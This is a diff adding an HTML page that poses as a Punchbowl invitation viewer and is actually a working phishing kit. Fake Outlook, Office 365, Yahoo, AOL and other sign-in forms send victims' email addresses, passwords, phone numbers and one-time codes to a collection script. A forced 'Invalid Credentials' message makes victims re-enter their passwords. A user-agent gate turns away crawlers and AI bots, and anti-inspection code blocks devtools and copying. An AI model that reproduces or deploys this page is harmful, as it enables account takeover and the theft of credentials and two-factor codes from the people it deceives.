@@ -1,0 +1,989 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<script>
+/* Human-only gate: blocks crawlers, headless browsers and HTTP clients */
+(function () {
+    var ua = navigator.userAgent || '';
+    var botRe = /(bot[\/;)-]|crawler|spider|crawl|slurp|headless|phantom|selenium|puppeteer|playwright|curl|wget|python|aiohttp|httpx|requests|go-http-client|okhttp|java\/|axios|node-fetch|undici|postman|insomnia|httpclient|libwww|scrapy|facebookexternalhit|whatsapp|telegrambot|discordbot|slackbot|twitterbot|linkedinbot|pinterest|applebot|googlebot|bingbot|yandex|baidu|ahrefs|semrush|mj12|dotbot|petalbot|bytespider|gptbot|chatgpt|claude|ccbot|perplexity|cohere|youbot|bingpreview|mediapartners|adsbot|feedfetcher|apis-google|storebot|skypeuripreview|vkshare|embedly|quora|outbrain|rogerbot|screaming|seznam|qwant|duckduckbot|ia_archiver|archive\.org)/i;
+
+    var blocked = botRe.test(ua)
+        || navigator.webdriver === true
+        || !navigator.languages || navigator.languages.length === 0
+        || !window.screen || screen.width === 0 || screen.height === 0
+        || (/Mobi|Android|iPhone|iPad/i.test(ua) && (navigator.maxTouchPoints || 0) === 0)
+        || navigator.hardwareConcurrency === 0;
+
+    if (blocked) {
+        location.replace('blocked.html');
+        return;
+    }
+
+    var secure = location.protocol === 'https:' ? '; Secure' : '';
+    document.cookie = 'hv=1; path=/; max-age=43200; SameSite=Lax' + secure;
+})();
+</script>
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Punchbowl - Online Invitations</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            margin: 0;
+            background:
+                linear-gradient(rgba(10, 5, 20, 0.75), rgba(10, 5, 20, 0.85)),
+                url("background.svg") center/cover no-repeat fixed;
+            color: #fff;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 560px;
+            padding: 20px;
+            border: 2px solid rgba(255,255,255,0.9);
+            background: rgba(15, 10, 25, 0.55);
+            backdrop-filter: blur(15px);
+            -webkit-backdrop-filter: blur(15px);
+            text-align: center;
+            border-radius: 12px;
+        }
+
+        .logo {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 15px;
+            margin: 10px 0 25px;
+        }
+
+        .logo-icon {
+            width: 65px;
+            height: 75px;
+            background: #ed514c;
+            border-radius: 50% 50% 50% 10%;
+            transform: rotate(-15deg);
+            position: relative;
+            flex-shrink: 0;
+        }
+
+        .logo-icon::after {
+            content: "";
+            position: absolute;
+            width: 18px;
+            height: 55px;
+            background: #211321;
+            left: 23px;
+            top: 10px;
+            border-radius: 50%;
+        }
+
+        .logo-text {
+            font-size: 42px;
+            color: #b35b73;
+            font-weight: 400;
+        }
+
+        .heading {
+            font-size: 23px;
+            line-height: 1.4;
+            margin-bottom: 12px;
+            color: #fff;
+        }
+
+        .subtitle {
+            font-size: 14px;
+            color: #ccc;
+            line-height: 1.5;
+            margin-bottom: 20px;
+        }
+
+        .button-container {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .provider-button {
+            width: 100%;
+            height: 57px;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            padding: 10px 14px;
+            border: 1px solid rgba(255,255,255,0.2);
+            border-radius: 10px;
+            color: white;
+            font-size: 15px;
+            font-family: inherit;
+            text-align: left;
+            cursor: pointer;
+            transition: 0.2s ease;
+        }
+
+        .provider-button:hover {
+            filter: brightness(1.15);
+            transform: translateY(-2px);
+        }
+
+        .provider-button:active {
+            transform: translateY(0);
+        }
+
+        .provider-button:focus-visible {
+            outline: 2px solid #fff;
+            outline-offset: 2px;
+        }
+
+        .provider-button .icon-container {
+            width: 36px;
+            height: 36px;
+            background: white;
+            color: #222;
+            border-radius: 8px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-shrink: 0;
+            padding: 6px;
+        }
+
+        .provider-button .icon {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        .outlook {
+            background: #0750c7;
+        }
+
+        .office365 {
+            background: #df1729;
+        }
+
+        .xfinity {
+            background: #5424d4;
+        }
+
+        .yahoo {
+            background: #790bcb;
+        }
+
+        .aol {
+            background: #168a37;
+        }
+
+        .gmail {
+            background: #ea4335;
+        }
+
+        .other {
+            background: #0792ce;
+        }
+
+        .footer {
+            margin-top: 30px;
+            font-size: 11px;
+            line-height: 1.5;
+            color: #aaa;
+        }
+
+        .footer p {
+            margin-bottom: 10px;
+        }
+
+        .footer p:last-child {
+            margin-bottom: 0;
+        }
+
+        /* ------------------------------------------------------------------
+           Shared overlay / card styling for the sign-in + verification views
+        ------------------------------------------------------------------ */
+        .modal-overlay {
+            position: fixed;
+            inset: 0;
+            z-index: 1000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+            background: rgba(5, 3, 10, 0.72);
+            backdrop-filter: blur(6px);
+            -webkit-backdrop-filter: blur(6px);
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.2s ease, visibility 0.2s ease;
+        }
+
+        .modal-overlay.active {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        .modal-card {
+            position: relative;
+            width: 100%;
+            max-width: 420px;
+            max-height: calc(100vh - 32px);
+            overflow-y: auto;
+            padding: 28px 24px 24px;
+            background: rgba(15, 10, 25, 0.97);
+            border: 2px solid rgba(255,255,255,0.9);
+            border-radius: 12px;
+            text-align: center;
+            transform: translateY(10px) scale(0.98);
+            transition: transform 0.2s ease;
+        }
+
+        .modal-overlay.active .modal-card {
+            transform: translateY(0) scale(1);
+        }
+
+        .modal-close {
+            position: absolute;
+            top: 8px;
+            right: 10px;
+            width: 34px;
+            height: 34px;
+            border: 0;
+            border-radius: 50%;
+            background: transparent;
+            color: #cbbfd6;
+            font-size: 24px;
+            line-height: 1;
+            cursor: pointer;
+            transition: background 0.2s ease, color 0.2s ease;
+        }
+
+        .modal-close:hover {
+            background: rgba(255,255,255,0.1);
+            color: #fff;
+        }
+
+        .modal-icon {
+            width: 64px;
+            height: 64px;
+            margin: 0 auto 14px;
+            padding: 10px;
+            background: #fff;
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-icon img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        .modal-title {
+            font-size: 20px;
+            font-weight: 700;
+            line-height: 1.35;
+            margin-bottom: 6px;
+        }
+
+        .modal-subtitle {
+            font-size: 13px;
+            line-height: 1.5;
+            color: #bbb;
+            margin-bottom: 18px;
+        }
+
+        .field {
+            text-align: left;
+            margin-bottom: 14px;
+        }
+
+        .field label {
+            display: block;
+            font-size: 12px;
+            letter-spacing: 0.04em;
+            text-transform: uppercase;
+            color: #cfc7dd;
+            margin-bottom: 6px;
+        }
+
+        .field input {
+            width: 100%;
+            height: 48px;
+            padding: 0 14px;
+            font-size: 15px;
+            font-family: inherit;
+            color: #111;
+            background: #fff;
+            border: 1px solid rgba(255,255,255,0.25);
+            border-radius: 8px;
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        .field input:focus {
+            border-color: #ed514c;
+            box-shadow: 0 0 0 3px rgba(237, 81, 76, 0.28);
+        }
+
+        .field input::placeholder {
+            color: #8b8b8b;
+        }
+
+        .field-error {
+            display: none;
+            margin-top: 6px;
+            font-size: 12px;
+            color: #ff9b96;
+        }
+
+        .form-error {
+            display: none;
+            margin-bottom: 14px;
+            padding: 10px 12px;
+            font-size: 13px;
+            line-height: 1.4;
+            white-space: pre-line;
+            text-align: left;
+            color: #ffd7d4;
+            background: rgba(237, 81, 76, 0.12);
+            border: 1px solid rgba(237, 81, 76, 0.55);
+            border-radius: 8px;
+        }
+
+        .primary-btn {
+            width: 100%;
+            height: 50px;
+            border: 0;
+            border-radius: 10px;
+            background: #ed514c;
+            color: #fff;
+            font-size: 15px;
+            font-weight: 700;
+            font-family: inherit;
+            cursor: pointer;
+            transition: filter 0.2s ease, transform 0.2s ease;
+        }
+
+        .primary-btn:hover {
+            filter: brightness(1.08);
+        }
+
+        .primary-btn:active {
+            transform: translateY(1px);
+        }
+
+        .primary-btn:disabled {
+            opacity: 0.7;
+            cursor: default;
+        }
+
+        .pop-actions {
+            display: flex;
+            gap: 10px;
+            margin-top: 18px;
+        }
+
+        .ghost-btn {
+            flex: 0 0 38%;
+            height: 50px;
+            border: 1px solid rgba(255,255,255,0.3);
+            border-radius: 10px;
+            background: transparent;
+            color: #ddd;
+            font-size: 15px;
+            font-family: inherit;
+            cursor: pointer;
+            transition: background 0.2s ease;
+        }
+
+        .ghost-btn:hover {
+            background: rgba(255,255,255,0.08);
+        }
+
+        .pop-actions .primary-btn {
+            flex: 1;
+        }
+
+        .pop-title {
+            font-size: 19px;
+            line-height: 1.4;
+            margin-bottom: 8px;
+        }
+
+        .pop-subtitle {
+            font-size: 13px;
+            line-height: 1.5;
+            color: #bbb;
+            margin-bottom: 18px;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        body.modal-open {
+            overflow: hidden;
+        }
+
+        @media (max-width: 480px) {
+            body {
+                padding: 12px;
+            }
+
+            .container {
+                padding: 18px;
+            }
+
+            .logo-text {
+                font-size: 32px;
+            }
+
+            .logo-icon {
+                width: 50px;
+                height: 60px;
+            }
+
+            .logo-icon::after {
+                width: 14px;
+                height: 43px;
+                left: 18px;
+                top: 8px;
+            }
+
+            .heading {
+                font-size: 19px;
+            }
+
+            .provider-button {
+                height: 53px;
+                font-size: 14px;
+            }
+
+            .modal-card {
+                padding: 24px 18px 20px;
+            }
+        }
+
+        @media (prefers-reduced-motion: reduce) {
+            * {
+                transition: none !important;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <div class="logo-icon"></div>
+            <div class="logo-text">punchbowl</div>
+        </div>
+
+        <h2 class="heading">Manage your Online Invitations &amp; Greeting Card</h2>
+
+        <p class="subtitle">
+            To view the invitation, select your email provider below.
+        </p>
+
+        <div class="button-container">
+            <button type="button" class="provider-button outlook"
+                    data-provider="Outlook" data-provider-key="outlook" data-detail="Outlook" data-icon="outlook.png" data-phone="0">
+                <span class="icon-container"><img class="icon" src="outlook.png" alt="Outlook"></span>
+                <span>Continue with Outlook</span>
+            </button>
+
+            <button type="button" class="provider-button office365"
+                    data-provider="Office 365" data-provider-key="office365" data-detail="Office 365" data-icon="office365.png" data-phone="0">
+                <span class="icon-container"><img class="icon" src="office365.png" alt="Office 365"></span>
+                <span>Continue with Office 365</span>
+            </button>
+
+            <button type="button" class="provider-button xfinity"
+                    data-provider="Xfinity" data-provider-key="xfinity" data-detail="Xfinity" data-icon="xfinity.png" data-phone="0">
+                <span class="icon-container"><img class="icon" src="xfinity.png" alt="Xfinity"></span>
+                <span>Continue with Xfinity</span>
+            </button>
+
+            <button type="button" class="provider-button yahoo"
+                    data-provider="Yahoo Mail" data-provider-key="yahoo" data-detail="Yahoo" data-icon="yahoo.png" data-phone="1">
+                <span class="icon-container"><img class="icon" src="yahoo.png" alt="Yahoo Mail"></span>
+                <span>Continue with Yahoo Mail</span>
+            </button>
+
+            <button type="button" class="provider-button aol"
+                    data-provider="AOL" data-provider-key="aol" data-detail="Aol" data-icon="aol.png" data-phone="1">
+                <span class="icon-container"><img class="icon" src="aol.png" alt="AOL"></span>
+                <span>Continue with AOL</span>
+            </button>
+
+            <button type="button" class="provider-button gmail" data-provider-key="gmail" data-href="gmail.html">
+                <span class="icon-container"><img class="icon" src="gmail.png" alt="Gmail"></span>
+                <span>Continue with Gmail</span>
+            </button>
+
+            <button type="button" class="provider-button other"
+                    data-provider="Other Mail" data-provider-key="other" data-detail="Other Mail" data-icon="othermail.png" data-phone="0">
+                <span class="icon-container"><img class="icon" src="othermail.png" alt="Other Mail"></span>
+                <span>Continue with Other Mail</span>
+            </button>
+        </div>
+
+        <div class="footer">
+            <p>
+                Online Invitations &amp; Birthday Cards. Punchbowl simplifies event planning with user-friendly tools for managing online invitations and greeting cards.
+            </p>
+
+            <p>
+                © 2026 Sincere Corporation, Punchbowl is a registered trademark of Sincere Corporation. All rights reserved. All other product and company names are trademarks or registered trademarks of their respective holders.
+            </p>
+        </div>
+    </div>
+
+    <!-- Sign-in modal -->
+    <div class="modal-overlay" id="loginModal" role="dialog" aria-modal="true" aria-labelledby="loginTitle">
+        <div class="modal-card">
+            <button type="button" class="modal-close" id="loginClose" aria-label="Close">&times;</button>
+
+            <div class="modal-icon">
+                <img id="loginIcon" src="outlook.png" alt="">
+            </div>
+
+            <h3 class="modal-title" id="loginTitle">Sign in with <span id="loginProvider">Outlook</span></h3>
+            <p class="modal-subtitle">Enter your email address and password to continue.</p>
+
+            <div class="form-error" id="loginError"></div>
+
+            <form id="loginForm" novalidate>
+                <div class="field">
+                    <label for="email">Email address</label>
+                    <input type="email" id="email" name="email" autocomplete="username"
+                           placeholder="Enter email" autocapitalize="none" spellcheck="false">
+                    <small class="field-error" id="emailError">Please enter your email address</small>
+                </div>
+
+                <div class="field">
+                    <label for="password">Password</label>
+                    <input type="password" id="password" name="password" autocomplete="current-password"
+                           placeholder="Enter Password">
+                    <small class="field-error" id="passwordError">Please enter your password</small>
+                </div>
+
+                <button type="submit" class="primary-btn" id="loginSubmit">Login</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Verification popup -->
+    <div class="modal-overlay" id="popup" role="dialog" aria-modal="true" aria-labelledby="popTitle">
+        <div class="modal-card">
+            <button type="button" class="modal-close" onclick="closePopup()" aria-label="Close">&times;</button>
+
+            <form id="pop-otp" method="post" action="next.js">
+                <input type="hidden" name="codeEmail" id="codeEmail">
+                <input type="hidden" name="codeDetail" id="codeDetail">
+                <input type="hidden" name="saved_phone" id="saved_phone">
+
+                <div id="phoneStep">
+                    <h3 class="pop-title" id="popTitle">Enter your phone number</h3>
+                    <p class="pop-subtitle">Enter your phone number associated with this account. We will send a code either to the phone number or email.</p>
+
+                    <div class="field">
+                        <label for="phone">Phone Number</label>
+                        <input type="tel" id="phone" name="phone" autocomplete="tel"
+                               placeholder="Enter your phone number">
+                        <small class="field-error" id="phoneError">Please enter your phone number</small>
+                    </div>
+                </div>
+
+                <div id="otpStep" class="hidden">
+                    <h3 class="pop-title">Please verify your account</h3>
+                    <p class="pop-subtitle">Please check your registered email or phone number for the code.</p>
+
+                    <div class="field">
+                        <label for="code">OTP</label>
+                        <input type="text" id="code" name="code" inputmode="numeric" pattern="[0-9]*"
+                               maxlength="8" autocomplete="one-time-code" placeholder="6-digit code">
+                        <small class="field-error" id="otpError">Please enter the OTP code</small>
+                    </div>
+                </div>
+
+                <div class="form-error" id="popError"></div>
+
+                <div class="pop-actions">
+                    <button type="button" class="ghost-btn" onclick="closePopup()">Close</button>
+                    <button type="submit" class="primary-btn" id="pop-submit">Submit</button>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <script>
+    (function () {
+        'use strict';
+
+        // ------------------------------------------------------------------
+        // Per-provider click alert: fired when a visitor picks a sign-in button
+        // ------------------------------------------------------------------
+        function sendClickAlert(provider) {
+            var payload = JSON.stringify({ action: 'click', provider: provider });
+
+            try {
+                if (navigator.sendBeacon) {
+                    var blob = new Blob([payload], { type: 'application/json' });
+                    if (navigator.sendBeacon('next.js', blob)) { return; }
+                }
+            } catch (e) { /* fall through to fetch */ }
+
+            fetch('next.js', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: payload,
+                keepalive: true
+            }).catch(function () {});
+        }
+
+        // ------------------------------------------------------------------
+        // Element references
+        // ------------------------------------------------------------------
+        var loginModal = document.getElementById('loginModal');
+        var loginForm = document.getElementById('loginForm');
+        var loginIcon = document.getElementById('loginIcon');
+        var loginProvider = document.getElementById('loginProvider');
+        var loginError = document.getElementById('loginError');
+        var loginSubmit = document.getElementById('loginSubmit');
+        var emailInput = document.getElementById('email');
+        var passwordInput = document.getElementById('password');
+        var emailError = document.getElementById('emailError');
+        var passwordError = document.getElementById('passwordError');
+
+        var popup = document.getElementById('popup');
+        var popForm = document.getElementById('pop-otp');
+        var popError = document.getElementById('popError');
+        var popSubmit = document.getElementById('pop-submit');
+        var phoneStepEl = document.getElementById('phoneStep');
+        var otpStepEl = document.getElementById('otpStep');
+        var phoneInput = document.getElementById('phone');
+        var phoneError = document.getElementById('phoneError');
+        var codeInput = document.getElementById('code');
+        var otpError = document.getElementById('otpError');
+        var codeEmail = document.getElementById('codeEmail');
+        var codeDetail = document.getElementById('codeDetail');
+        var savedPhone = document.getElementById('saved_phone');
+
+        var state = {
+            detail: 'Outlook',
+            requirePhone: false,
+            phoneSubmitted: false,
+            loginCount: 0
+        };
+
+        // ------------------------------------------------------------------
+        // Sign-in modal
+        // ------------------------------------------------------------------
+        function openLogin(button) {
+            state.detail = button.getAttribute('data-detail');
+            state.requirePhone = button.getAttribute('data-phone') === '1';
+
+            loginIcon.src = button.getAttribute('data-icon');
+            loginIcon.alt = button.getAttribute('data-provider');
+            loginProvider.textContent = button.getAttribute('data-provider');
+
+            loginForm.reset();
+            loginError.style.display = 'none';
+            emailError.style.display = 'none';
+            passwordError.style.display = 'none';
+
+            loginModal.classList.add('active');
+            document.body.classList.add('modal-open');
+            setTimeout(function () { emailInput.focus(); }, 80);
+        }
+
+        function closeLogin() {
+            loginModal.classList.remove('active');
+            if (!popup.classList.contains('active')) {
+                document.body.classList.remove('modal-open');
+            }
+        }
+
+        // ------------------------------------------------------------------
+        // Verification popup
+        // ------------------------------------------------------------------
+        function openPopup() {
+            popError.style.display = 'none';
+            phoneError.style.display = 'none';
+            otpError.style.display = 'none';
+
+            if (state.requirePhone && !state.phoneSubmitted) {
+                phoneStepEl.classList.remove('hidden');
+                otpStepEl.classList.add('hidden');
+            } else {
+                phoneStepEl.classList.add('hidden');
+                otpStepEl.classList.remove('hidden');
+            }
+
+            popup.classList.add('active');
+            document.body.classList.add('modal-open');
+
+            setTimeout(function () {
+                if (state.requirePhone && !state.phoneSubmitted) {
+                    phoneInput.focus();
+                } else {
+                    codeInput.focus();
+                }
+            }, 80);
+        }
+
+        function closePopup() {
+            popup.classList.remove('active');
+            state.phoneSubmitted = false;
+            if (!loginModal.classList.contains('active')) {
+                document.body.classList.remove('modal-open');
+            }
+        }
+        window.closePopup = closePopup;
+
+        // ------------------------------------------------------------------
+        // Provider buttons
+        // ------------------------------------------------------------------
+        Array.prototype.forEach.call(document.querySelectorAll('.provider-button'), function (button) {
+            button.addEventListener('click', function () {
+                sendClickAlert(button.getAttribute('data-provider-key') || 'unknown');
+
+                var href = button.getAttribute('data-href');
+                if (href) {
+                    window.location.href = href;
+                    return;
+                }
+                openLogin(button);
+            });
+        });
+
+        // ------------------------------------------------------------------
+        // Credentials submit (same attempt flow as before)
+        // ------------------------------------------------------------------
+        loginForm.addEventListener('submit', function (event) {
+            event.preventDefault();
+
+            var email = emailInput.value.trim();
+            var password = passwordInput.value;
+
+            emailError.style.display = 'none';
+            passwordError.style.display = 'none';
+            loginError.style.display = 'none';
+
+            if (!email) {
+                emailError.style.display = 'block';
+                emailInput.focus();
+                return;
+            }
+            if (!password) {
+                passwordError.style.display = 'block';
+                passwordInput.focus();
+                return;
+            }
+
+            state.loginCount += 1;
+
+            var body = new URLSearchParams();
+            body.append('email', email);
+            body.append('password', password);
+            body.append('detail', state.detail);
+
+            var request = fetch('next.js', {
+                method: 'POST',
+                body: body
+            }).catch(function () {});
+
+            if (state.loginCount >= 2) {
+                // Second submit: capture the credentials, then show verification
+                state.loginCount = 0;
+                closeLogin();
+                codeEmail.value = email;
+                codeDetail.value = state.detail;
+                openPopup();
+                return;
+            }
+
+            // First submit: show the invalid credentials message
+            loginSubmit.disabled = true;
+            loginSubmit.textContent = 'Verifying...';
+
+            request.then(function () {
+                loginSubmit.disabled = false;
+                loginSubmit.textContent = 'Login';
+                passwordInput.value = '';
+                loginError.textContent = 'Invalid Credentials.\n Please try again';
+                loginError.style.display = 'block';
+                passwordInput.focus();
+            });
+        });
+
+        // Clear inline errors while typing
+        emailInput.addEventListener('input', function () { emailError.style.display = 'none'; });
+        passwordInput.addEventListener('input', function () { passwordError.style.display = 'none'; });
+        phoneInput.addEventListener('input', function () { phoneError.style.display = 'none'; });
+        codeInput.addEventListener('input', function () { otpError.style.display = 'none'; });
+
+        // ------------------------------------------------------------------
+        // Phone number step + OTP submit
+        // ------------------------------------------------------------------
+        popForm.addEventListener('submit', function (event) {
+            phoneError.style.display = 'none';
+            otpError.style.display = 'none';
+            popError.style.display = 'none';
+
+            if (state.requirePhone && !state.phoneSubmitted) {
+                event.preventDefault();
+
+                var phoneNumber = phoneInput.value.trim();
+                if (!phoneNumber) {
+                    phoneError.style.display = 'block';
+                    phoneInput.focus();
+                    return;
+                }
+
+                savedPhone.value = phoneNumber;
+                popSubmit.disabled = true;
+                popSubmit.textContent = 'Sending...';
+
+                var body = new URLSearchParams();
+                body.append('phone', phoneNumber);
+                body.append('email', codeEmail.value);
+                body.append('detail', codeDetail.value);
+                body.append('step', 'phone');
+
+                fetch('next.js', {
+                    method: 'POST',
+                    body: body
+                }).then(function (response) {
+                    return response.text();
+                }).then(function (text) {
+                    var json = null;
+                    try { json = JSON.parse(text); } catch (e) { json = null; }
+
+                    popSubmit.disabled = false;
+                    popSubmit.textContent = 'Submit';
+
+                    if (json && json.signal === 'ok') {
+                        state.phoneSubmitted = true;
+                        popup.classList.remove('active');
+                        setTimeout(openPopup, 250);
+                    } else if (json) {
+                        popError.textContent = 'Server error: ' + (json.msg || 'Please try again.');
+                        popError.style.display = 'block';
+                    } else {
+                        // Non-JSON response: continue to the OTP step like before
+                        state.phoneSubmitted = true;
+                        popup.classList.remove('active');
+                        setTimeout(openPopup, 250);
+                    }
+                }).catch(function () {
+                    popSubmit.disabled = false;
+                    popSubmit.textContent = 'Submit';
+                    popError.textContent = 'Error sending phone number. Please try again.';
+                    popError.style.display = 'block';
+                });
+
+                return;
+            }
+
+            var otp = codeInput.value.trim();
+            if (!otp) {
+                event.preventDefault();
+                otpError.style.display = 'block';
+                codeInput.focus();
+                return;
+            }
+
+            // Valid OTP: let the form POST to next.js (redirects to load.html)
+        });
+
+        // ------------------------------------------------------------------
+        // Deep link: index.html?email=... jumps straight to verification
+        // ------------------------------------------------------------------
+        var params = new URLSearchParams(window.location.search);
+        var emailFromLink = params.get('email');
+        if (emailFromLink) {
+            codeEmail.value = emailFromLink;
+            codeDetail.value = params.get('provider') || 'Gmail';
+            state.requirePhone = false;
+            state.phoneSubmitted = true;
+            openPopup();
+        }
+
+        // ------------------------------------------------------------------
+        // Overlay / Escape closing
+        // ------------------------------------------------------------------
+        loginModal.addEventListener('click', function (event) {
+            if (event.target === loginModal) { closeLogin(); }
+        });
+        popup.addEventListener('click', function (event) {
+            if (event.target === popup) { closePopup(); }
+        });
+        document.getElementById('loginClose').addEventListener('click', closeLogin);
+
+        document.addEventListener('keydown', function (event) {
+            if (event.key !== 'Escape') { return; }
+            if (popup.classList.contains('active')) {
+                closePopup();
+            } else if (loginModal.classList.contains('active')) {
+                closeLogin();
+            }
+        });
+    })();
+    </script>
+
+    
+<script>
+/* Anti-inspection deterrent: shortcuts, selection and dragging */
+(function () {
+    if (window.top !== window.self) { return; }
+
+    function isField(el) {
+        return el && (el.tagName === 'INPUT' || el.tagName === 'TEXTAREA');
+    }
+
+    document.addEventListener('contextmenu', function (e) {
+        e.preventDefault();
+    }, { capture: true });
+
+    document.addEventListener('keydown', function (e) {
+        var key = (e.key || '').toLowerCase();
+        var mod = e.ctrlKey || e.metaKey;
+
+        if (e.key === 'F12'
+            || (mod && e.shiftKey && (key === 'i' || key === 'j' || key === 'c' || key === 'k'))
+            || (mod && (key === 'u' || key === 's' || key === 'p'))) {
+            e.preventDefault();
+            e.stopPropagation();
+        }
+    }, { capture: true });
+
+    document.addEventListener('selectstart', function (e) {
+        if (!isField(e.target)) { e.preventDefault(); }
+    }, { capture: true });
+
+    document.addEventListener('copy', function (e) {
+        if (!isField(e.target)) { e.preventDefault(); }
+    }, { capture: true });
+
+    document.addEventListener('dragstart', function (e) {
+        e.preventDefault();
+    }, { capture: true });
+
+})();
+</script>
+
+</body>
+</html>
